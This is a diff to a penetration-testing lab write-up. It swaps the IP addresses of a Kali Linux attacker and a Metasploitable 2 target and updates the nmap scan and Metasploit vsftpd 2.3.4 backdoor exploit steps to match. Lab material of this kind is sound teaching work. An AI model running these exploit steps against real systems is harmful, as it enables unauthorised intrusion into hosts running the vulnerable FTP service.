@@ -17,9 +17,9 @@ To ensure a secure testing environment, a virtual network was configured using O
 
     Static IP Assignment:
 
-        Kali Linux: 192.168.56.11
+        Kali Linux: 192.168.56.10
 
-        Metasploitable 2: 192.168.56.10
+        Metasploitable 2: 192.168.56.11
 
 
 3. Phase 1: Reconnaissance (Scanning)
@@ -29,7 +29,7 @@ To ensure a secure testing environment, a virtual network was configured using O
    Command:
    Bash
 
-   nmap -sV 192.168.56.10
+   nmap -sV 192.168.56.11
 
    Key Finding:
 The scan revealed that Port 21 was open, running vsftpd 2.3.4. This specific version is known to contain a malicious backdoor.
@@ -47,7 +47,7 @@ Steps:
 
     Select Exploit: use exploit/unix/ftp/vsftpd_234_backdoor
 
-    Set Target IP: set RHOSTS 192.168.56.10
+    Set Target IP: set RHOSTS 192.168.56.11
 
     Execute: exploit
 
